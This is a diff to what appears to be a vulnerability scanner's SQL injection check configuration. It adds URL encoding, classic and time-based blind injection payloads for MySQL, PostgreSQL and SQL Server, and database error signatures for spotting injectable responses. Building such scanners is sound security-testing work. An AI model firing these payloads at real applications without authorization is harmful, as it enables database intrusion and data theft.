@@ -3,6 +3,7 @@
   "type": "sql-injection",
   "cwe": "CWE-89",
   "severity": "high",
+  "encoders": ["url_encode"],
   "fuzz_params": {
     "id": "1",
     "Submit": "Submit",
@@ -11,14 +12,20 @@
   "payloads": [
     "'",
     "''",
-    "`",
-    "\"",
+    "\"" ,
+    "`)",
     "';",
     "' OR '1'='1",
+    "' OR 1=1--",
+    "\" OR \"1\"=\"1",
     "1' ORDER BY 1--+",
     "' OR 1=1#",
     "' UNION SELECT NULL--", 
-    "' UNION SELECT NULL, NULL--"
+    "' UNION SELECT NULL, NULL--",
+    "1' AND (SELECT 1 FROM (SELECT(SLEEP(5)))a)--",
+    "1' AND 1=(SELECT COUNT(*) FROM GENERATE_SERIES(1,5000000))--",
+    "1 WAITFOR DELAY '0:0:5'--",
+    "1' AND (SELECT 1337 FROM PG_SLEEP(5))--"
   ],
   "signatures": [
     "SQL syntax",
@@ -30,6 +37,16 @@
     "Unclosed quotation mark after the character string",
     "Warning: mysql_fetch_assoc()",
     "Warning: pg_exec()",
-    "Microsoft OLE DB Provider for SQL Server"
+    "Microsoft OLE DB Provider for SQL Server",
+    "java.sql.SQLException",
+    "org.hibernate.exception.SQLGrammarException",
+    "org.apache.derby.client.am.SqlException",
+    "com.mysql.jdbc.exceptions",
+    "hsqldb.jdbc",
+    "JDBC Driver",
+    "SQLState",
+    "unexpected token",
+    "invalid input syntax for",
+    "Syntax error or access violation"
   ]
 }
